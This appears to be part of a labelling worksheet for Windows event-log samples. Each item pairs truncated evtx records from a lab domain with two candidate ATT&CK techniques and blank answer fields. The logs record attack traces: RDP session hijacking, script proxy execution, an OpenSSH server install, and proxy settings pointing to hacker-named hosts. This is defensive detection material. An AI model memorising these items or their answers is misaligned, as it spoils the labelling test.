+[3] 2021-05-14 21:01:05.370029+00:00 EventID=4779 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs01.offsec.lan
+    AccountName=admmig
+    AccountDomain=OFFSEC
+    LogonID=0x00000000013b5e1e
+    SessionName=RDP-Tcp#8
+    ClientName=JUMP01
+    ClientAddress=10.23.23.9
+[4] 2021-05-14 21:01:05.572712+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=fs01.offsec.lan
+    SubjectUserSid=S-1-5-18
+    SubjectUserName=FS01$
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x00000000000003e7
+    NewProcessId=0x0000000000000714
+    NewProcessName=C:\Windows\System32\TSTheme.exe
+    TokenElevationType=%%1938
+    ProcessId=0x000000000000028c
+    CommandLin
+... (ban day du o labels/kappa_cua_so/)
+----------------------------------------------------------------------
+
+  LUA CHON 1 : T1563 — Remote Service Session Hijacking
+  LUA CHON 2 : T1021 — Remote Services
+
+  PHAN XU :
+  LY DO   :
+  PHUT    :
+
+
+## [27/30] evtx-0254
+
+----------------------------------------------------------------------
+So su kien: 12
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4624, 4674, 4688
+May: srvdefender01.offsec.lan
+Khoang thoi gian: 2021-04-26 15:16:03.001966+00:00 den 2021-04-26 15:16:04.284763+00:00
+
+[1] 2021-04-26 15:16:03.001966+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=srvdefender01.offsec.lan
+    SubjectUserSid=S-1-5-18
+    SubjectUserName=SRVDEFENDER01$
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x00000000000003e7
+    NewProcessId=0x0000000000001548
+    NewProcessName=C:\Windows\System32\cscript.exe
+    TokenElevationType=%%1936
+    ProcessId=0x0000000000001638
+    CommandLine="C:\Windows\system32\cscript.exe" /nologo "MonitorKnowledgeDiscovery.vbs"
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+    ParentProcessName=C:\Program Files\Microsoft Monitoring Agent\Agent\MonitoringHost.exe
+    MandatoryLabel=S-1-16-16384
+[2] 2021-04-26 15:16:03.019913+00:00 EventID=4688 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=srvdefender01.offsec.lan
+    SubjectUserSid=S-1-5-18
+    SubjectUserName=SRVDEFENDER01$
+    SubjectDomainName=OFFSEC
+    SubjectLogonId=0x00000000000003e7
+    NewProcessId=0x0000000000000780
+    NewProcessName=C:\Windows\System32\conhost.exe
+    TokenElevationType=%%1936
+    ProcessId=0x0000000000001548
+    CommandLine=\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+    ParentProcessName=C:\Windows\System32\cscript.exe
+    MandatoryLabel=S-1-16-16384
+[3] 2021-04-26 15:16:03.978994+00:00 EventID=4624 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=srvdefender01.offsec.lan
+    SubjectUserSid=S-1-0-0
+    SubjectUserName=-
+    SubjectDomainName=-
+    SubjectLogonId=0x0000000000000000
+    TargetUserSid=S-1-5-21-4230534742-2542757381-3142984815-1111
+    TargetUserName=admmig
+    TargetDomainName=OFFSEC
+    TargetLogonId=0x0000000005429550
+    LogonType=3
+    LogonProcessName=NtLmSsp
+    AuthenticationPackageName=NTLM
+    WorkstationName=-
+    LogonGuid={00000000-0000-
+... (ban day du o labels/kappa_cua_so/)
+----------------------------------------------------------------------
+
+  LUA CHON 1 : T1216 — System Script Proxy Execution
+  LUA CHON 2 : T1021 — Remote Services
+
+  PHAN XU :
+  LY DO   :
+  PHUT    :
+
+
+## [28/30] evtx-0257
+
+----------------------------------------------------------------------
+So su kien: 30
+Kenh: Microsoft-Windows-PowerShell/Operational
+Nguon: Microsoft-Windows-PowerShell
+Event ID: 40961, 40962, 4103, 4104, 53504
+May: win10-02.offsec.lan
+Khoang thoi gian: 2021-04-22 10:02:14.393938+00:00 den 2021-04-22 10:04:37.671488+00:00
+
+[1] 2021-04-22 10:02:14.393938+00:00 EventID=4103 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    ContextInfo=Severity = Informational Host Name = ConsoleHost Host Version = 5.1.19041.906 Host ID = 95e96d56-040a-43c5-9b7c-b459d24bbb56 Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.ex...
+    Payload=CommandInvocation(PSConsoleHostReadLine): "PSConsoleHostReadLine"
+[2] 2021-04-22 10:02:14.406252+00:00 EventID=4104 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    MessageNumber=1
+    MessageTotal=1
+    ScriptBlockText=Add-WindowsCapability -Online -Name OpenSSH.Server~~~~0.0.1.0
+    ScriptBlockId=fa9d0714-1fcd-4765-ab4f-ccea100a4b1a
+[3] 2021-04-22 10:02:14.619045+00:00 EventID=4103 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    ContextInfo=Severity = Informational Host Name = ConsoleHost Host Version = 5.1.19041.906 Host ID = 95e96d56-040a-43c5-9b7c-b459d24bbb56 Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.ex...
+    Payload=CommandInvocation(Set-Alias): "Set-Alias" ParameterBinding(Set-Alias): name="Name"; value="Apply-WindowsUnattend" ParameterBinding(Set-Alias): name="Value"; value="Use-WindowsUnattend"
+[4] 2021-04-22 10:02:14.619905+00:00 EventID=4103 Channel=Microsoft-Windows-PowerShell/Operational Provider=Microsoft-Windows-PowerShell Computer=win10-02.offsec.lan
+    ContextInfo=Severity = Informational Host Name = ConsoleHost Host Version = 5.1.19041.906 Host ID = 95e96d56-040a-43c5-9b7c-b459d24bbb56 Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.ex...
+    Payload=CommandInvocation(Set-Alias): "Set-Alias" ParameterBinding(Set-Alias): name="Name"; value="Add-ProvisionedAppxPackage" ParameterBinding(Set-Alias): name="Value
+... (ban day du o labels/kappa_cua_so/)
+----------------------------------------------------------------------
+
+  LUA CHON 1 : T1685 — Disable or Modify Tools
+  LUA CHON 2 : T1021 — Remote Services
+
+  PHAN XU :
+  LY DO   :
+  PHUT    :
+
+
+## [29/30] evtx-0260
+
+----------------------------------------------------------------------
+So su kien: 10
+Kenh: Microsoft-Windows-WinINet-Config/ProxyConfigChanged
+Nguon: Microsoft-Windows-WinINet-Config
+Event ID: 5600
+May: WIN
+Khoang thoi gian: 2023-04-14 08:22:34.833517+00:00 den 2023-04-14 08:25:12.223471+00:00
+
+[1] 2023-04-14 08:22:34.833517+00:00 EventID=5600 Channel=Microsoft-Windows-WinINet-Config/ProxyConfigChanged Provider=Microsoft-Windows-WinINet-Config Computer=WIN
+    fAutoDetect=False
+    pwszProxy=http://hacker-proxy.lan:123
+[2] 2023-04-14 08:22:34.835985+00:00 EventID=5600 Channel=Microsoft-Windows-WinINet-Config/ProxyConfigChanged Provider=Microsoft-Windows-WinINet-Config Computer=WIN
+    fAutoDetect=False
+    pwszProxy=http://hacker-proxy.lan:123
+[3] 2023-04-14 08:24:15.211905+00:00 EventID=5600 Channel=Microsoft-Windows-WinINet-Config/ProxyConfigChanged Provider=Microsoft-Windows-WinINet-Config Computer=WIN
+    fAutoDetect=False
+[4] 2023-04-14 08:24:36.076008+00:00 EventID=5600 Channel=Microsoft-Windows-WinINet-Config/ProxyConfigChanged Provider=Microsoft-Windows-WinINet-Config Computer=WIN
+    fAutoDetect=False
+    pwszAutoConfigUrl=http://hacker-bypass.com/
+[5] 2023-04-14 08:24:41.577044+00:00 EventID=5600 Channel=Microsoft-Windows-WinINet-Config/ProxyConfigChanged Provider=Microsoft-Windows-WinINet-Config Computer=WIN
+    fAutoDetect=False
+    pwszAutoConfigUrl=http://hacker-bypass.com/
+    pwszProxy=http://hacker-proxy.lan:123
+[6] 2023-04-14 08:24:41.580343+00:00 EventID=5600 Channel=Microsoft-Windows-WinINet-Config/ProxyConfigChanged Provider=Microsoft-Windows-WinINet-Config Computer=WIN
+    fAutoDetect=False
+    pwszAutoConfigUrl=http://hacker-bypass.com/
+    pwszProxy=http://hacker-proxy.lan:123
+[7] 2023-04-14 08:24:56.364288+00:00 EventID=5600 Channel=Microsoft-Windows-WinINet-Config/ProxyConfigChanged Provider=Microsoft-Windows-WinINet-Config Computer=WIN
+    fAutoDetect=False
+    pwszAutoConfigUrl=http://hacker-bypass.com/
+    pwszProxy=http://hacker-proxy.lan:123
+[8] 2023-04-14 08:24:56.368073+00:00 EventID=5600 Channel=Microsoft-Windows-WinINet-Config/ProxyConfigChanged Provider=Microsoft-Windows-WinINet-Config Computer=WIN
+    fAutoDetect=False
+    pwszAutoConfigUrl=http://hacker-bypass.com/
+    pwszProxy=http://hacker-
+... (ban day du o labels/kappa_cua_so/)
+----------------------------------------------------------------------
+
+  LUA CHON 1 : T1218 — System Binary Proxy Execution
+  LUA CHON 2 : T1090 — Proxy
+
+  PHAN XU :
+  LY DO   :
+  PHUT    :
+
+
+## [30/30] evtx-0262
+
+----------------------------------------------------------------------
+So su kien: 32
+Kenh: Microsoft-Windows-BitLocker/BitLocker Management
+Nguon: Microsoft-Windows-BitLocker-API
+Event ID: 4122, 768, 775, 780, 793, 796, 817, 840
+May: DESKTOP-7GBMVRG, GUAPOS-PC, WIN-47PN2IE7CTG
+Khoang thoi gian: 2022-10-31 10:10:43.870758+00:00 den 2022-11-11 05:41:52.837618+00:00
+
+[1] 2022-11-01 03:45:34.902161+00:00 EventID=4122 Channel=Microsoft-Windows-BitLocker/BitLocker Management Provider=Microsoft-Windows-BitLocker-API Computer=WIN-47PN2IE7CTG
+    LocalizedText=ISA Bridge: PCI\VEN_1022&DEV_790E (PCI standard ISA bridge) PCI-to-PCI Bridge: PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_1022&DEV_43EA (PCI-to-PCI Bri...
+[2] 2022-11-01 03:46:56.820745+00:00 EventID=4122 Channel=Microsoft-Windows-BitLocker/BitLocker Management Provider=Microsoft-Windows-BitLocker-API Computer=DESKTOP-7GBMVRG
+    LocalizedText=ISA Bridge: PCI\VEN_1022&DEV_790E (PCI standard ISA bridge) PCI-to-PCI Bridge: PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_1022&DEV_43EA (PCI-to-PCI Bri...
+[3] 2022-11-01 04:00:38.216171+00:00 EventID=4122 Channel=Microsoft-Windows-BitLocker/BitLocker Management Provider=Microsoft-Windows-BitLocker-API Computer=DESKTOP-7GBMVRG
+    LocalizedText=ISA Bridge: PCI\VEN_1022&DEV_790E (PCI standard ISA bridge) PCI-to-PCI Bridge: PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_1022&DEV_43EA (PCI-to-PCI Bri...
+[4] 2022-11-01 04:03:14.709251+00:00 EventID=4122 Channel=Microsoft-Windows-BitLocker/BitLocker Management Provider=Microsoft-Windows-BitLocker-API Computer=DESKTOP-7GBMVRG
+    LocalizedText=ISA Bridge: PCI\VEN_1022&DEV_790E (PCI standard ISA bridge) PCI-to-PCI Bridge: PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_1022&DEV_43EA (PCI-to-PCI Bri...
+[5] 2022-10-31 10:10:43.870758+00:00 EventID=4122 Channel=Microsoft-Windows-BitLocker/BitLocker Management Provider=Microsoft-Windows-BitLocker-API Computer=DESKTOP-7GBMVRG
+    LocalizedText=ISA Bridge: PCI\VEN_1022&DEV_790E (PCI standard ISA bridge) PCI-to-PCI Bridge: PCI\VEN_1022&DEV_1484 (PCI-to-PCI Bridge) PCI\VEN_102
+... (ban day du o labels/kappa_cua_so/)
+----------------------------------------------------------------------
+
+  LUA CHON 1 : T1685 — Disable or Modify Tools
+  LUA CHON 2 : T1486 — Data Encrypted for Impact
+
+  PHAN XU :
+  LY DO   :
+  PHUT    :
+
